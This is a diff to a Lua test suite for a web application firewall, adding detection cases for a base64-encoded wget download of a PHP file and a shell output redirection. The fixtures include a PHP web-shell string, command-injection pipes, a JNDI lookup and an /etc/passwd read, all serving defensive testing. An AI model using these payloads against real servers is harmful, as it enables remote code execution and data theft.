@@ -9,7 +9,8 @@ local logged, now = {}, 1000
 _G.ngx = {
   now           = function() return now end,
   decode_base64 = function(s) return s:find("^PD9waHAg") and "<?php system($_GET[1]);?>"
-    or s:find("TzoxMjM6ImEi", 1, true) and 'O:123:"a"' or nil end,
+    or s:find("TzoxMjM6ImEi", 1, true) and 'O:123:"a"'
+    or s:find("^d2dldCAtTyBh") and "wget -O a.php http://a.gr/x.txt" or nil end,
   log           = function(_, ...) logged[#logged + 1] = table.concat({ ... }) end,
   ERR           = 0, WARN = 1, INFO = 2,
   ctx           = {},
@@ -50,7 +51,7 @@ local IDS = { 101, 102, 103, 104, 201, 202, 302, 306, 308, 310, 312, 313, 314, 3
               301, 303, 304, 305, 307, 309, 318, 319, 322, 323, 324, 325, 326, 327, 328, 330, 331, 334, 601, 605, 606, 611,
               701, 702, 329, 333, 440, 503, 530, 10004, 10005, 10006, 10007, 10008, 10009, 10010, 10011, 10013, 10017,
               10018, 10019, 10020, 10025, 10026, 10029, 10030, 10034, 10035, 10036, 10037, 10042, 10043,
-              10001, 10002, 10003, 10014, 10016, 10021, 10022, 10024, 10027, 10028, 10031, 10033, 10038, 10039, 10040, 10041, 10044 }
+              10001, 10002, 10003, 10014, 10016, 10021, 10022, 10024, 10027, 10028, 10031, 10033, 10038, 10039, 10040, 10041, 10044, 338, 339 }
 table.sort(IDS)
 local NAME = req.MODE
 for _, id in ipairs(IDS) do
@@ -178,6 +179,8 @@ for id, t in pairs({ -- the query's: the engine's tag is the twin's
   [314] = { "a=1|curl", "PAY_PIPE_CURL" }, [315] = { "a=1|bash", "PAY_PIPE_BASH" }, [316] = { "a=1|sh%20", "PAY_PIPE_SH" },
   [317] = { "a=`id`", "PAY_BACKTICK" }, [320] = { "a=${jndi:x}", "RCE" }, [332] = { "a=system($_GET[1])", "SUPERGLOBAL" },
   [335] = { "f=/etc/passwd", "LFI_ABS" }, [801] = { "debug=1", "DBG_DEBUG" },
+  [338] = { "a=d2dldCAtTyBhLnBocCBodHRwOi8vYS5nci94LnR4dA==", "NESTED_SHELL_FETCH_TO_EXEC" },
+  [339] = { "c=id+2>%261", "PAY_REDIR_STDOUT" },
 }) do HIT[id] = { { uri = "/x", args = t[1] }, t[2], "", t[2] } end
 -- the query's and the body's
 local FORM = { ["content-type"] = "application/x-www-form-urlencoded" }
@@ -398,17 +401,17 @@ do
   local max = cfg.max_scan_len
   set_only({ 101, 312, 602 })
   local BY_LINE = "101,103,301,302,303,304,305,306,307,309,318,319,320,322,323,324,"
-    .. "325,326,327,328,329,330,331,332,333,334,335,503,530,601,605,606,611,701,702,"
+    .. "325,326,327,328,329,330,331,332,333,334,335,339,503,530,601,605,606,611,701,702,"
     .. "10011,10017,10018,10019,10020,10029,10030,10034,10035,10036,10042,10043,10044"
   local BY_ARGS = "301,303,304,305,306,307,309,310,312,313,314,315,316,317,318,319,322,"
-    .. "323,324,325,326,327,328,330,331,334,335,601,605,606,611,701,702,801,"
+    .. "323,324,325,326,327,328,330,331,334,335,339,601,605,606,611,701,702,801,"
     .. "10001,10002,10003,10005,10006,10008,10009,10014,10016"
   local BOTH = "101,103,301,302,303,304,305,306,307,309,310,312,313,314,315,316,317,318,319,320,"
-    .. "322,323,324,325,326,327,328,329,330,331,332,333,334,335,503,530,601,605,606,611,701,702,801,"
+    .. "322,323,324,325,326,327,328,329,330,331,332,333,334,335,339,503,530,601,605,606,611,701,702,801,"
     .. "10001,10002,10003,10005,10006,10008,10009,10011,10014,10016,10017,10018,10019,10020,10029,10030,"
     .. "10034,10035,10036,10042,10043,10044"
-  for _, c in ipairs({ { 4096, max, 58, BY_LINE, "", "lua_only1" }, { len, 1024, 63, BY_ARGS, "lua_only1", "" },
-                       { len, 4096, 63, BY_ARGS, "lua_only1", "" }, { 4096, 4096, 41, BOTH, "", "" } }) do
+  for _, c in ipairs({ { 4096, max, 59, BY_LINE, "", "lua_only1" }, { len, 1024, 64, BY_ARGS, "lua_only1", "" },
+                       { len, 4096, 64, BY_ARGS, "lua_only1", "" }, { 4096, 4096, 42, BOTH, "", "" } }) do
     cfg.uri_scan_len, cfg.max_scan_len = c[1], c[2]
     fresh()
     ask({ uri = "/b", args = "f=../../a&b=1;wget x" }, {})
@@ -635,7 +638,7 @@ do
   now = now + 1
   ask({ uri = "/a", headers = { ["user-agent"] = BROWSER } }, {})
   local l = lines("waf_request_summary", n)
-  check(#l == 1 and l[1] == "[cfm_waf] kind=waf_request_summary v=1 window=300 start=300000 rules=105 not_loaded=612"
+  check(#l == 1 and l[1] == "[cfm_waf] kind=waf_request_summary v=1 window=300 start=300000 rules=107 not_loaded=612"
     .. " off=- asked=4 clean=1 more_headers=1 no_answer=0 raised=0 error=0 r104=1/0/1/0/0/0 r410=1/0/0/0/0/0",
     "the line: " .. tostring(l[1]))
   now = now + 900
@@ -679,7 +682,7 @@ do
     [10035] = "cl=241 te= ct=application/x-www-form", [10042] = "cl=40000 te= ct=application/json", [10043] = "cl= te= ct=",
     [10021] = "te= ct=multipart/form-data; boundary=x", [10022] = "cl= te= ct=multipart/form-data",
     [10028] = "te= ct=application/json", [10033] = "te= ct=multipart/form-data", [10038] = "te= ct=application/json",
-    [10039] = "te= ct=multipart/form-data",
+    [10039] = "te= ct=multipart/form-data", [338] = "cl= te= ct=",
     [613] = "ct=a/b", [10023] = "ua=php2shell-1 ct=",
   }
   for _, id in ipairs(IDS) do
